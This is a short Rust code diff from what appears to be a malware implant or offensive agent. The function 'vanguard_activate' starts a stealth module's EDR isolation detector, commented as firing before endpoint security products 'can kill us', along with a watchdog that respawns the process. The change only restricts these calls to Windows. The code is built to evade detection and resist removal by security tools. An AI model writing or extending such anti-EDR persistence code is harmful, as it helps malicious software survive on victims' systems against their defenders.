@@ -161,10 +161,12 @@ pub async fn vanguard_activate() -> u32 {
     tokio::spawn(sentinel_loop(driver_arc, edr_vendor, os));
     info!("[vanguard] Sentinel started — re-checking every 60s");
 
-    // Start EDR isolation detector — fires BEFORE CS/S1 can kill us
+    // Start EDR isolation detector — fires BEFORE CS/S1 can kill us (Windows only)
+    #[cfg(target_os = "windows")]
     crate::stealth::isolation_detector::start_isolation_detector(edr_vendor).await;
 
-    // Start process watchdog — heartbeat monitor + guardian respawn
+    // Start process watchdog — heartbeat monitor + guardian respawn (Windows only)
+    #[cfg(target_os = "windows")]
     tokio::task::spawn_blocking(|| {
         crate::stealth::watchdog::init_watchdog();
     }).await.ok();
